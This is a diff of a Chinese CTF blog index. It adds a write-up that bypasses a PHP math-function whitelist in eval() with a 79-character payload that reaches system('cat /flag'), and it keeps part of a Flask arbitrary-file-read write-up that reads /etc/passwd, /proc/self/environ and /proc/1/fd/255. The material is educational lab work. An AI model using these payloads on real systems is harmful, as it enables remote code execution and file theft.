@@ -3834,6 +3834,198 @@
     <div class="md-post__meta md-meta">
       <ul class="md-meta__list">
         <li class="md-meta__item">
+          <time datetime="2026-12-09 18:10:00+00:00">2026-12-09</time></li>
+        
+          <li class="md-meta__item">
+            分类于
+            
+              <a href="../php/" class="md-meta__link">PHP</a>, 
+              <a href="./" class="md-meta__link">Web</a>, 
+              <a href="../%E4%BB%A3%E7%A0%81%E6%89%A7%E8%A1%8C/" class="md-meta__link">代码执行</a></li>
+        
+        
+          
+          <li class="md-meta__item">
+            
+              需要 2 分钟阅读时间
+            
+          </li>
+        
+        
+      </ul>
+      
+    </div>
+  </header>
+  <div class="md-post__content md-typeset">
+    <h2 id="eval-79-getshell"><a class="toclink" href="../../math-whitelist-eval-getshell/">数学函数白名单里的 eval：一行 79 字符的 getshell</a></h2>
+<blockquote>
+<p><strong>题目类型</strong>：PHP 代码执行 — 函数白名单 + 禁用引号 + 长度限制</p>
+<p><strong>Flag</strong>：<code>CTF2{cc78979d-e5c0-44dc-8316-f71278d14f8c}</code></p>
+</blockquote>
+<hr />
+<h3 id="_1"><a class="toclink" href="../../math-whitelist-eval-getshell/#_1">题目源码</a></h3>
+<div class="language-php highlight"><pre><span></span><code><span id="__span-39-1"><a id="__codelineno-39-1" name="__codelineno-39-1" href="#__codelineno-39-1"></a><span class="cp">&lt;?php</span>
+</span><span id="__span-39-2"><a id="__codelineno-39-2" name="__codelineno-39-2" href="#__codelineno-39-2"></a><span class="nb">error_reporting</span><span class="p">(</span><span class="mi">0</span><span class="p">);</span>
+</span><span id="__span-39-3"><a id="__codelineno-39-3" name="__codelineno-39-3" href="#__codelineno-39-3"></a><span class="c1">//听说你很喜欢数学，不知道你是否爱它胜过爱flag</span>
+</span><span id="__span-39-4"><a id="__codelineno-39-4" name="__codelineno-39-4" href="#__codelineno-39-4"></a><span class="k">if</span><span class="p">(</span><span class="o">!</span><span class="nb">isset</span><span class="p">(</span><span class="nv">$_GET</span><span class="p">[</span><span class="s1">'c'</span><span class="p">])){</span>
+</span><span id="__span-39-5"><a id="__codelineno-39-5" name="__codelineno-39-5" href="#__codelineno-39-5"></a>    <span class="nb">show_source</span><span class="p">(</span><span class="no">__FILE__</span><span class="p">);</span>
+</span><span id="__span-39-6"><a id="__codelineno-39-6" name="__codelineno-39-6" href="#__codelineno-39-6"></a><span class="p">}</span><span class="k">else</span><span class="p">{</span>
+</span><span id="__span-39-7"><a id="__codelineno-39-7" name="__codelineno-39-7" href="#__codelineno-39-7"></a>    <span class="c1">//例子 c=20-1</span>
+</span><span id="__span-39-8"><a id="__codelineno-39-8" name="__codelineno-39-8" href="#__codelineno-39-8"></a>    <span class="nv">$content</span> <span class="o">=</span> <span class="nv">$_GET</span><span class="p">[</span><span class="s1">'c'</span><span class="p">];</span>
+</span><span id="__span-39-9"><a id="__codelineno-39-9" name="__codelineno-39-9" href="#__codelineno-39-9"></a>    <span class="k">if</span> <span class="p">(</span><span class="nb">strlen</span><span class="p">(</span><span class="nv">$content</span><span class="p">)</span> <span class="o">&gt;=</span> <span class="mi">80</span><span class="p">)</span> <span class="p">{</span>
+</span><span id="__span-39-10"><a id="__codelineno-39-10" name="__codelineno-39-10" href="#__codelineno-39-10"></a>        <span class="k">die</span><span class="p">(</span><span class="s2">"太长了不会算"</span><span class="p">);</span>
+</span><span id="__span-39-11"><a id="__codelineno-39-11" name="__codelineno-39-11" href="#__codelineno-39-11"></a>    <span class="p">}</span>
+</span><span id="__span-39-12"><a id="__codelineno-39-12" name="__codelineno-39-12" href="#__codelineno-39-12"></a>    <span class="nv">$blacklist</span> <span class="o">=</span> <span class="p">[</span><span class="s1">' '</span><span class="p">,</span> <span class="s1">'\t'</span><span class="p">,</span> <span class="s1">'\r'</span><span class="p">,</span> <span class="s1">'\n'</span><span class="p">,</span><span class="s1">'\''</span><span class="p">,</span> <span class="s1">'"'</span><span class="p">,</span> <span class="s1">'`'</span><span class="p">,</span> <span class="s1">'\['</span><span class="p">,</span> <span class="s1">'\]'</span><span class="p">];</span>
+</span><span id="__span-39-13"><a id="__codelineno-39-13" name="__codelineno-39-13" href="#__codelineno-39-13"></a>    <span class="k">foreach</span> <span class="p">(</span><span class="nv">$blacklist</span> <span class="k">as</span> <span class="nv">$blackitem</span><span class="p">)</span> <span class="p">{</span>
+</span><span id="__span-39-14"><a id="__codelineno-39-14" name="__codelineno-39-14" href="#__codelineno-39-14"></a>        <span class="k">if</span> <span class="p">(</span><span class="nb">preg_match</span><span class="p">(</span><span class="s1">'/'</span> <span class="o">.</span> <span class="nv">$blackitem</span> <span class="o">.</span> <span class="s1">'/m'</span><span class="p">,</span> <span class="nv">$content</span><span class="p">))</span> <span class="p">{</span>
+</span><span id="__span-39-15"><a id="__codelineno-39-15" name="__codelineno-39-15" href="#__codelineno-39-15"></a>            <span class="k">die</span><span class="p">(</span><span class="s2">"请不要输入奇奇怪怪的字符"</span><span class="p">);</span>
+</span><span id="__span-39-16"><a id="__codelineno-39-16" name="__codelineno-39-16" href="#__codelineno-39-16"></a>        <span class="p">}</span>
+</span><span id="__span-39-17"><a id="__codelineno-39-17" name="__codelineno-39-17" href="#__codelineno-39-17"></a>    <span class="p">}</span>
+</span><span id="__span-39-18"><a id="__codelineno-39-18" name="__codelineno-39-18" href="#__codelineno-39-18"></a>    <span class="c1">//常用数学函数http://www.w3school.com.cn/php/php_ref_math.asp</span>
+</span><span id="__span-39-19"><a id="__codelineno-39-19" name="__codelineno-39-19" href="#__codelineno-39-19"></a>    <span class="nv">$whitelist</span> <span class="o">=</span> <span class="p">[</span><span class="s1">'abs'</span><span class="p">,</span><span class="s1">'acos'</span><span class="p">,</span><span class="o">...</span> <span class="s1">'sin'</span><span class="p">,</span><span class="s1">'sinh'</span><span class="p">,</span><span class="s1">'sqrt'</span><span class="p">,</span><span class="s1">'srand'</span><span class="p">,</span><span class="s1">'tan'</span><span class="p">,</span><span class="s1">'tanh'</span><span class="p">];</span>
+</span><span id="__span-39-20"><a id="__codelineno-39-20" name="__codelineno-39-20" href="#__codelineno-39-20"></a>    <span class="nb">preg_match_all</span><span class="p">(</span><span class="s1">'/[a-zA-Z_\x7f-\xff][a-zA-Z_0-9\x7f-\xff]*/'</span><span class="p">,</span> <span class="nv">$content</span><span class="p">,</span> <span class="nv">$used_funcs</span><span class="p">);</span>
+</span><span id="__span-39-21"><a id="__codelineno-39-21" name="__codelineno-39-21" href="#__codelineno-39-21"></a>    <span class="k">foreach</span> <span class="p">(</span><span class="nv">$used_funcs</span><span class="p">[</span><span class="mi">0</span><span class="p">]</span> <span class="k">as</span> <span class="nv">$func</span><span class="p">)</span> <span class="p">{</span>
+</span><span id="__span-39-22"><a id="__codelineno-39-22" name="__codelineno-39-22" href="#__codelineno-39-22"></a>        <span class="k">if</span> <span class="p">(</span><span class="o">!</span><span class="nb">in_array</span><span class="p">(</span><span class="nv">$func</span><span class="p">,</span> <span class="nv">$whitelist</span><span class="p">))</span> <span class="p">{</span>
+</span><span id="__span-39-23"><a id="__codelineno-39-23" name="__codelineno-39-23" href="#__codelineno-39-23"></a>            <span class="k">die</span><span class="p">(</span><span class="s2">"请不要输入奇奇怪怪的函数"</span><span class="p">);</span>
+</span><span id="__span-39-24"><a id="__codelineno-39-24" name="__codelineno-39-24" href="#__codelineno-39-24"></a>        <span class="p">}</span>
+</span><span id="__span-39-25"><a id="__codelineno-39-25" name="__codelineno-39-25" href="#__codelineno-39-25"></a>    <span class="p">}</span>
+</span><span id="__span-39-26"><a id="__codelineno-39-26" name="__codelineno-39-26" href="#__codelineno-39-26"></a>    <span class="c1">//帮你算出答案</span>
+</span><span id="__span-39-27"><a id="__codelineno-39-27" name="__codelineno-39-27" href="#__codelineno-39-27"></a>    <span class="k">eval</span><span class="p">(</span><span class="s1">'echo '</span><span class="o">.</span><span class="nv">$content</span><span class="o">.</span><span class="s1">';'</span><span class="p">);</span>
+</span><span id="__span-39-28"><a id="__codelineno-39-28" name="__codelineno-39-28" href="#__codelineno-39-28"></a><span class="p">}</span>
+</span></code></pre></div>
+<hr />
+<h3 id="_2"><a class="toclink" href="../../math-whitelist-eval-getshell/#_2">四个限制，卡死了常规思路</a></h3>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-40-1"><a id="__codelineno-40-1" name="__codelineno-40-1" href="#__codelineno-40-1"></a>① 长度 &lt; 80
+</span><span id="__span-40-2"><a id="__codelineno-40-2" name="__codelineno-40-2" href="#__codelineno-40-2"></a>② 不能有空格、引号、反引号、方括号
+</span><span id="__span-40-3"><a id="__codelineno-40-3" name="__codelineno-40-3" href="#__codelineno-40-3"></a>③ 出现的每个"单词"必须在上面的数学函数白名单里
+</span><span id="__span-40-4"><a id="__codelineno-40-4" name="__codelineno-40-4" href="#__codelineno-40-4"></a>④ 最后会 eval('echo ' . $content . ';')
+</span></code></pre></div>
+<p><strong>矛盾很明确：</strong></p>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-41-1"><a id="__codelineno-41-1" name="__codelineno-41-1" href="#__codelineno-41-1"></a>想执行命令 → 要写 system
+</span><span id="__span-41-2"><a id="__codelineno-41-2" name="__codelineno-41-2" href="#__codelineno-41-2"></a>但 system 不在白名单 → 被 ③ 拦
+</span><span id="__span-41-3"><a id="__codelineno-41-3" name="__codelineno-41-3" href="#__codelineno-41-3"></a>想用引号写 "system" 字符串 → 被 ② 拦
+</span></code></pre></div>
+<p><strong>唯一的出路是：用白名单里的函数，把 <code>system</code> 这个名字</strong>拼<strong>出来。</strong></p>
+<hr />
+<h3 id="_get"><a class="toclink" href="../../math-whitelist-eval-getshell/#_get">解法：用数学函数拼出 "_GET"</a></h3>
+<h4 id="payload"><a class="toclink" href="../../math-whitelist-eval-getshell/#payload">Payload</a></h4>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-42-1"><a id="__codelineno-42-1" name="__codelineno-42-1" href="#__codelineno-42-1"></a>?c=$pi=base_convert(37907361743,10,36)(dechex(1598506324));($$pi){pi}(($$pi){abs})&amp;pi=system&amp;abs=cat /flag
+</span></code></pre></div>
+<h4 id="_3"><a class="toclink" href="../../math-whitelist-eval-getshell/#_3">拆开看每一步</a></h4>
+<p><strong>① <code>base_convert(37907361743,10,36)</code> → <code>"hex2bin"</code></strong></p>
+<p><strong><code>base_convert</code> 能把十进制转成 36 进制，而 36 进制用的字符集正好是 <code>0-9a-z</code>——也就是小写字母。</strong></p>
+<p><strong>所以任何一个纯小写字母的函数名，都能用 <code>base_convert(十进制数, 10, 36)</code> 拼出来。</strong></p>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-43-1"><a id="__codelineno-43-1" name="__codelineno-43-1" href="#__codelineno-43-1"></a>37907361743 转成 36 进制 = hex2bin
+</span></code></pre></div>
+<p><strong><code>hex2bin</code> 不在白名单里，但它现在只是一个</strong>字符串<strong>，不是被调用的函数名，所以 ③ 检查不到它。</strong></p>
+<p><strong>② <code>dechex(1598506324)</code> → <code>"5f474554"</code></strong></p>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-44-1"><a id="__codelineno-44-1" name="__codelineno-44-1" href="#__codelineno-44-1"></a>1598506324 的十六进制 = 5f474554
+</span><span id="__span-44-2"><a id="__codelineno-44-2" name="__codelineno-44-2" href="#__codelineno-44-2"></a>5f 47 45 54            = _  G  E  T
+</span></code></pre></div>
+<p><strong>③ <code>hex2bin("5f474554")</code> → <code>"_GET"</code></strong></p>
+<p><strong>于是 <code>$pi = "_GET"</code>。</strong></p>
+<p><strong>为什么变量名叫 <code>$pi</code>？因为 <code>pi</code> 在白名单里，<code>$pi</code> 提取出来的标识符就是 <code>pi</code>，能通过 ③。</strong></p>
+<p><strong>④ <code>($$pi){pi}</code> → <code>$_GET{pi}</code> → <code>$_GET['pi']</code></strong></p>
+<ul>
+<li><code>$$pi</code> 是可变变量：<code>$pi</code> 的值是 <code>"_GET"</code>，所以 <code>$$pi</code> 就是 <code>$_GET</code></li>
+<li><code>{pi}</code> 用<strong>花括号</strong>代替方括号——<strong>因为方括号被黑名单拦了，花括号没拦</strong></li>
+<li>数组用 <code>{'pi'}</code> 取值，等价于 <code>['pi']</code></li>
+</ul>
+<p><strong>⑤ <code>(($$pi){abs})</code> → <code>$_GET['abs']</code></strong></p>
+<p><strong>abs 也在白名单里，同理。</strong></p>
+<p><strong>⑥ 最终 eval 展开</strong></p>
+<div class="language-php highlight"><pre><span></span><code><span id="__span-45-1"><a id="__codelineno-45-1" name="__codelineno-45-1" href="#__codelineno-45-1"></a><span class="x">echo $_GET['pi']($_GET['abs']);</span>
+</span></code></pre></div>
+<p><strong>代入参数后就是：</strong></p>
+<div class="language-php highlight"><pre><span></span><code><span id="__span-46-1"><a id="__codelineno-46-1" name="__codelineno-46-1" href="#__codelineno-46-1"></a><span class="x">echo system('cat /flag');</span>
+</span></code></pre></div>
+<hr />
+<h3 id="_4"><a class="toclink" href="../../math-whitelist-eval-getshell/#_4">为什么每个标识符都能过白名单</a></h3>
+<p><strong><code>preg_match_all</code> 抓出来的"单词"只有这些：</strong></p>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-47-1"><a id="__codelineno-47-1" name="__codelineno-47-1" href="#__codelineno-47-1"></a>pi
+</span><span id="__span-47-2"><a id="__codelineno-47-2" name="__codelineno-47-2" href="#__codelineno-47-2"></a>base_convert
+</span><span id="__span-47-3"><a id="__codelineno-47-3" name="__codelineno-47-3" href="#__codelineno-47-3"></a>dechex
+</span><span id="__span-47-4"><a id="__codelineno-47-4" name="__codelineno-47-4" href="#__codelineno-47-4"></a>pi
+</span><span id="__span-47-5"><a id="__codelineno-47-5" name="__codelineno-47-5" href="#__codelineno-47-5"></a>abs
+</span></code></pre></div>
+<p><strong>全部在白名单里。</strong><code>hex2bin</code> 和 <code>_GET</code> 都是<strong>运行时才拼出来的字符串</strong>，源码里根本没出现这两个词。</p>
+<p><strong>这就是这题的核心思想：白名单检查的是</strong>源码文本<strong>，而代码执行发生在</strong>运行时<strong>——两者之间有缝。</strong></p>
+<hr />
+<h3 id="_5"><a class="toclink" href="../../math-whitelist-eval-getshell/#_5">长度正好卡在线上</a></h3>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-48-1"><a id="__codelineno-48-1" name="__codelineno-48-1" href="#__codelineno-48-1"></a>$pi=base_convert(37907361743,10,36)(dechex(1598506324));($$pi){pi}(($$pi){abs})
+</span></code></pre></div>
+<p><strong>79 个字符，限制是 <code>&lt; 80</code>。差了 1 个字符就过不去。</strong></p>
+<p><strong>这也是这类题的特点：payload 不是随便写的，是抠出来的。</strong></p>
+<hr />
+<table>
+<thead>
+<tr>
+<th>限制</th>
+<th>绕过手段</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>禁用引号</td>
+<td>用 <code>hex2bin</code> + <code>dechex</code> 拼字符串</td>
+</tr>
+<tr>
+<td>函数白名单</td>
+<td>用 <code>base_convert(...,10,36)</code> 拼出不在名单里的函数名</td>
+</tr>
+<tr>
+<td>禁用方括号</td>
+<td>用 <code>{key}</code> 花括号取数组元素</td>
+</tr>
+<tr>
+<td>长度 &lt; 80</td>
+<td>变量名用最短的 <code>$pi</code>，不写多余空格</td>
+</tr>
+<tr>
+<td>标识符检查</td>
+<td>只出现白名单函数名，其余全是运行时字符串</td>
+</tr>
+</tbody>
+</table>
+<hr />
+<details class="note">
+<summary>完整请求</summary>
+<div class="language-bash highlight"><pre><span></span><code><span id="__span-49-1"><a id="__codelineno-49-1" name="__codelineno-49-1" href="#__codelineno-49-1"></a>curl<span class="w"> </span>-s<span class="w"> </span>-G<span class="w"> </span><span class="s2">"http://目标/"</span><span class="w"> </span><span class="se">\</span>
+</span><span id="__span-49-2"><a id="__codelineno-49-2" name="__codelineno-49-2" href="#__codelineno-49-2"></a><span class="w">  </span>--data-urlencode<span class="w"> </span><span class="s1">'c=$pi=base_convert(37907361743,10,36)(dechex(1598506324));($$pi){pi}(($$pi){abs})'</span><span class="w"> </span><span class="se">\</span>
+</span><span id="__span-49-3"><a id="__codelineno-49-3" name="__codelineno-49-3" href="#__codelineno-49-3"></a><span class="w">  </span>--data-urlencode<span class="w"> </span><span class="s1">'pi=system'</span><span class="w"> </span><span class="se">\</span>
+</span><span id="__span-49-4"><a id="__codelineno-49-4" name="__codelineno-49-4" href="#__codelineno-49-4"></a><span class="w">  </span>--data-urlencode<span class="w"> </span><span class="s1">'abs=cat /flag'</span>
+</span></code></pre></div>
+<p><strong>输出开头会多一个 <code>_GET</code>，那是 <code>eval</code> 里 <code>echo</code> 把赋值结果也打出来了，不影响。</strong></p>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-50-1"><a id="__codelineno-50-1" name="__codelineno-50-1" href="#__codelineno-50-1"></a>_GETCTF2{cc78979d-e5c0-44dc-8316-f71278d14f8c}
+</span></code></pre></div>
+</details>
+<details class="note">
+<summary>这题踩的坑</summary>
+<p><strong>① <code>1598506324</code> 是 <code>_GET</code> 不是 <code>_POST</code></strong></p>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-51-1"><a id="__codelineno-51-1" name="__codelineno-51-1" href="#__codelineno-51-1"></a>_GET  → 0x5f474554 → 1598506324
+</span><span id="__span-51-2"><a id="__codelineno-51-2" name="__codelineno-51-2" href="#__codelineno-51-2"></a>_POST → 0x5f504f5354 → 409369269076
+</span></code></pre></div>
+<p><strong>换一种超全局变量，数字要跟着换。</strong>用错的话 <code>hex2bin</code> 出来是别的键名，整条链就断。</p>
+<p><strong>② 忘了方括号也被禁</strong></p>
+<p><strong><code>$_GET['pi']</code> 写不出来——<code>[</code> <code>]</code> 在黑名单里。</strong>必须用 <code>{pi}</code>。</p>
+<p><strong>③ 以为 <code>hex2bin</code> 能直接写</strong></p>
+<p><strong>它不在白名单里，写出来就 <code>die</code>。</strong>必须用 <code>base_convert</code> 拼。</p>
+<p><strong>④ 变量名随便起</strong></p>
+<p><strong><code>$a</code>、<code>$x</code> 都不行——<code>a</code>、<code>x</code> 不在白名单。</strong><code>pi</code>、<code>abs</code>、<code>sin</code> 这些才是"合法变量名"。</p>
+<p><strong>⑤ 长度超了</strong></p>
+<p><strong>79 是很紧的余量，多一个分号、多一个空格就 <code>太长了不会算</code>。</strong></p>
+</details>
+    
+    
+  </div>
+</article>
+      
+        <article class="md-post md-post--excerpt">
+  <header class="md-post__header">
+    
+    <div class="md-post__meta md-meta">
+      <ul class="md-meta__list">
+        <li class="md-meta__item">
           <time datetime="2026-12-08 18:30:00+00:00">2026-12-08</time></li>
         
           <li class="md-meta__item">
@@ -3866,7 +4058,7 @@
 <hr />
 <h3 id="_1"><a class="toclink" href="../../flask-proc-file-read/#_1">题目概述</a></h3>
 <p>一个 Flask 小站，首页写着 “Welcome to My Flask App”，按钮是 “Read example txt”。点下去 URL 变成：</p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-39-1"><a id="__codelineno-39-1" name="__codelineno-39-1" href="#__codelineno-39-1"></a>/file?f=example.txt
+<div class="language-text highlight"><pre><span></span><code><span id="__span-26-1"><a id="__codelineno-26-1" name="__codelineno-26-1" href="#__codelineno-26-1"></a>/file?f=example.txt
 </span></code></pre></div>
 <p><code>f</code> 直接决定读哪个文件，没有任何过滤。拿到任意文件读取之后，这题真正的考点在 <code>/proc</code>：能不能从进程的虚拟文件里把 flag 挖出来。</p>
 <p>出题人埋了三层：</p>
@@ -3881,64 +4073,64 @@
 <h3 id="_2"><a class="toclink" href="../../flask-proc-file-read/#_2">解题过程</a></h3>
 <h4 id="step-1"><a class="toclink" href="../../flask-proc-file-read/#step-1">Step 1：确认任意文件读取</a></h4>
 <p>把 <code>f</code> 换成系统文件：</p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-40-1"><a id="__codelineno-40-1" name="__codelineno-40-1" href="#__codelineno-40-1"></a>/file?f=/etc/passwd
+<div class="language-text highlight"><pre><span></span><code><span id="__span-27-1"><a id="__codelineno-27-1" name="__codelineno-27-1" href="#__codelineno-27-1"></a>/file?f=/etc/passwd
 </span></code></pre></div>
 <p>直接读出 passwd 内容。</p>
 <p>判断：<code>f</code> 被原样拼进 <code>open()</code>，没有路径限制，任意文件读取成立。</p>
 <h4 id="step-2"><a class="toclink" href="../../flask-proc-file-read/#step-2">Step 2：读源码，确认写法</a></h4>
 <p>先看应用的启动命令和源码，确认这个读取原语：</p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-41-1"><a id="__codelineno-41-1" name="__codelineno-41-1" href="#__codelineno-41-1"></a>/file?f=/app/main.py
+<div class="language-text highlight"><pre><span></span><code><span id="__span-28-1"><a id="__codelineno-28-1" name="__codelineno-28-1" href="#__codelineno-28-1"></a>/file?f=/app/main.py
 </span></code></pre></div>
 <p>关键部分是：</p>
-<div class="language-python highlight"><pre><span></span><code><span id="__span-42-1"><a id="__codelineno-42-1" name="__codelineno-42-1" href="#__codelineno-42-1"></a><span class="nd">@app</span><span class="o">.</span><span class="n">route</span><span class="p">(</span><span class="s1">'/file'</span><span class="p">)</span>
-</span><span id="__span-42-2"><a id="__codelineno-42-2" name="__codelineno-42-2" href="#__codelineno-42-2"></a><span class="k">def</span><span class="w"> </span><span class="nf">file</span><span class="p">():</span>
-</span><span id="__span-42-3"><a id="__codelineno-42-3" name="__codelineno-42-3" href="#__codelineno-42-3"></a>    <span class="n">file_name</span> <span class="o">=</span> <span class="n">request</span><span class="o">.</span><span class="n">args</span><span class="o">.</span><span class="n">get</span><span class="p">(</span><span class="s1">'f'</span><span class="p">)</span>
-</span><span id="__span-42-4"><a id="__codelineno-42-4" name="__codelineno-42-4" href="#__codelineno-42-4"></a>    <span class="k">if</span> <span class="ow">not</span> <span class="n">file_name</span><span class="p">:</span>
-</span><span id="__span-42-5"><a id="__codelineno-42-5" name="__codelineno-42-5" href="#__codelineno-42-5"></a>        <span class="k">return</span> <span class="s2">"Error: No file parameter provided."</span><span class="p">,</span> <span class="mi">400</span>
-</span><span id="__span-42-6"><a id="__codelineno-42-6" name="__codelineno-42-6" href="#__codelineno-42-6"></a>    <span class="k">try</span><span class="p">:</span>
-</span><span id="__span-42-7"><a id="__codelineno-42-7" name="__codelineno-42-7" href="#__codelineno-42-7"></a>        <span class="k">with</span> <span class="nb">open</span><span class="p">(</span><span class="n">file_name</span><span class="p">,</span> <span class="s1">'r'</span><span class="p">)</span> <span class="k">as</span> <span class="n">file</span><span class="p">:</span>
-</span><span id="__span-42-8"><a id="__codelineno-42-8" name="__codelineno-42-8" href="#__codelineno-42-8"></a>            <span class="n">content</span> <span class="o">=</span> <span class="n">file</span><span class="o">.</span><span class="n">read</span><span class="p">()</span>
-</span><span id="__span-42-9"><a id="__codelineno-42-9" name="__codelineno-42-9" href="#__codelineno-42-9"></a>        <span class="k">return</span> <span class="n">content</span>
+<div class="language-python highlight"><pre><span></span><code><span id="__span-29-1"><a id="__codelineno-29-1" name="__codelineno-29-1" href="#__codelineno-29-1"></a><span class="nd">@app</span><span class="o">.</span><span class="n">route</span><span class="p">(</span><span class="s1">'/file'</span><span class="p">)</span>
+</span><span id="__span-29-2"><a id="__codelineno-29-2" name="__codelineno-29-2" href="#__codelineno-29-2"></a><span class="k">def</span><span class="w"> </span><span class="nf">file</span><span class="p">():</span>
+</span><span id="__span-29-3"><a id="__codelineno-29-3" name="__codelineno-29-3" href="#__codelineno-29-3"></a>    <span class="n">file_name</span> <span class="o">=</span> <span class="n">request</span><span class="o">.</span><span class="n">args</span><span class="o">.</span><span class="n">get</span><span class="p">(</span><span class="s1">'f'</span><span class="p">)</span>
+</span><span id="__span-29-4"><a id="__codelineno-29-4" name="__codelineno-29-4" href="#__codelineno-29-4"></a>    <span class="k">if</span> <span class="ow">not</span> <span class="n">file_name</span><span class="p">:</span>
+</span><span id="__span-29-5"><a id="__codelineno-29-5" name="__codelineno-29-5" href="#__codelineno-29-5"></a>        <span class="k">return</span> <span class="s2">"Error: No file parameter provided."</span><span class="p">,</span> <span class="mi">400</span>
+</span><span id="__span-29-6"><a id="__codelineno-29-6" name="__codelineno-29-6" href="#__codelineno-29-6"></a>    <span class="k">try</span><span class="p">:</span>
+</span><span id="__span-29-7"><a id="__codelineno-29-7" name="__codelineno-29-7" href="#__codelineno-29-7"></a>        <span class="k">with</span> <span class="nb">open</span><span class="p">(</span><span class="n">file_name</span><span class="p">,</span> <span class="s1">'r'</span><span class="p">)</span> <span class="k">as</span> <span class="n">file</span><span class="p">:</span>
+</span><span id="__span-29-8"><a id="__codelineno-29-8" name="__codelineno-29-8" href="#__codelineno-29-8"></a>            <span class="n">content</span> <span class="o">=</span> <span class="n">file</span><span class="o">.</span><span class="n">read</span><span class="p">()</span>
+</span><span id="__span-29-9"><a id="__codelineno-29-9" name="__codelineno-29-9" href="#__codelineno-29-9"></a>        <span class="k">return</span> <span class="n">content</span>
 </span></code></pre></div>
 <p><code>open(file_name)</code> 直接吃用户输入，连 <code>realpath</code> 都没有，所以绝对路径、<code>../</code> 都能用。源码里没有 flag，说明 flag 不在应用层。</p>
 <h4 id="step-3"><a class="toclink" href="../../flask-proc-file-read/#step-3">Step 3：读自己的环境变量，撞到诱饵</a></h4>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-43-1"><a id="__codelineno-43-1" name="__codelineno-43-1" href="#__codelineno-43-1"></a>/file?f=/proc/self/environ
+<div class="language-text highlight"><pre><span></span><code><span id="__span-30-1"><a id="__codelineno-30-1" name="__codelineno-30-1" href="#__codelineno-30-1"></a>/file?f=/proc/self/environ
 </span></code></pre></div>
 <p>返回里 <code>FLAG=not_here</code>，其余是 <code>KUBERNETES_*</code>、<code>HOSTNAME</code>、<code>DEBIAN_FRONTEND</code> 这类容器环境变量。</p>
 <p>判断：<code>self</code> 是当前跑 Flask 的进程，它的 FLAG 已经被改成假值，不能停在这。</p>
 <p><img alt="self/environ 里是 not_here" src="../../../assets/images/flask-proc-file-read/02-self-environ.png" /></p>
 <h4 id="step-4-pid-1"><a class="toclink" href="../../flask-proc-file-read/#step-4-pid-1">Step 4：换 PID 1，找启动脚本</a></h4>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-44-1"><a id="__codelineno-44-1" name="__codelineno-44-1" href="#__codelineno-44-1"></a>/file?f=/proc/1/cmdline
+<div class="language-text highlight"><pre><span></span><code><span id="__span-31-1"><a id="__codelineno-31-1" name="__codelineno-31-1" href="#__codelineno-31-1"></a>/file?f=/proc/1/cmdline
 </span></code></pre></div>
 <p>返回：</p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-45-1"><a id="__codelineno-45-1" name="__codelineno-45-1" href="#__codelineno-45-1"></a>/bin/bash/start.sh
+<div class="language-text highlight"><pre><span></span><code><span id="__span-32-1"><a id="__codelineno-32-1" name="__codelineno-32-1" href="#__codelineno-32-1"></a>/bin/bash/start.sh
 </span></code></pre></div>
 <p>实际字节是 <code>/bin/bash\x00/start.sh\x00</code>，<code>/proc/*/cmdline</code> 用 <code>\0</code> 分隔参数，所以显示出来像连在一起。</p>
 <p>判断：容器 1 号进程是 bash，跑的是 <code>/start.sh</code>。直接读它：</p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-46-1"><a id="__codelineno-46-1" name="__codelineno-46-1" href="#__codelineno-46-1"></a>/file?f=/start.sh
+<div class="language-text highlight"><pre><span></span><code><span id="__span-33-1"><a id="__codelineno-33-1" name="__codelineno-33-1" href="#__codelineno-33-1"></a>/file?f=/start.sh
 </span></code></pre></div>
 <p><strong>404</strong>，<code>File not found.</code>。脚本运行到一半把自己删了，正常路径读不到。</p>
 <h4 id="step-5-proc1fd"><a class="toclink" href="../../flask-proc-file-read/#step-5-proc1fd">Step 5：从 <code>/proc/1/fd</code> 把删掉的脚本读回来</a></h4>
 <p>bash 执行脚本时会把脚本文件挂在 <strong>fd 255</strong> 上；<code>rm</code> 只删目录项，inode 和 fd 还在，于是：</p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-47-1"><a id="__codelineno-47-1" name="__codelineno-47-1" href="#__codelineno-47-1"></a>/file?f=/proc/1/fd/255
+<div class="language-text highlight"><pre><span></span><code><span id="__span-34-1"><a id="__codelineno-34-1" name="__codelineno-34-1" href="#__codelineno-34-1"></a>/file?f=/proc/1/fd/255
 </span></code></pre></div>
 <p>读出了完整脚本：</p>
-<div class="language-bash highlight"><pre><span></span><code><span id="__span-48-1"><a id="__codelineno-48-1" name="__codelineno-48-1" href="#__codelineno-48-1"></a><span class="ch">#!/bin/bash</span>
-</span><span id="__span-48-2"><a id="__codelineno-48-2" name="__codelineno-48-2" href="#__codelineno-48-2"></a>
-</span><span id="__span-48-3"><a id="__codelineno-48-3" name="__codelineno-48-3" href="#__codelineno-48-3"></a><span class="nv">FLAG_UUID</span><span class="o">=</span><span class="k">$(</span>uuidgen<span class="k">)</span>
-</span><span id="__span-48-4"><a id="__codelineno-48-4" name="__codelineno-48-4" href="#__codelineno-48-4"></a><span class="nv">FLAG_FILE</span><span class="o">=</span><span class="s2">"/flag_</span><span class="si">${</span><span class="nv">FLAG_UUID</span><span class="si">}</span><span class="s2">"</span>
-</span><span id="__span-48-5"><a id="__codelineno-48-5" name="__codelineno-48-5" href="#__codelineno-48-5"></a><span class="nb">echo</span><span class="w"> </span><span class="nv">$FLAG</span><span class="w"> </span>&gt;<span class="w"> </span><span class="nv">$FLAG_FILE</span>
-</span><span id="__span-48-6"><a id="__codelineno-48-6" name="__codelineno-48-6" href="#__codelineno-48-6"></a><span class="nv">FLAG</span><span class="o">=</span>not
-</span><span id="__span-48-7"><a id="__codelineno-48-7" name="__codelineno-48-7" href="#__codelineno-48-7"></a><span class="nb">export</span><span class="w"> </span><span class="nv">FLAG</span><span class="o">=</span>not_here
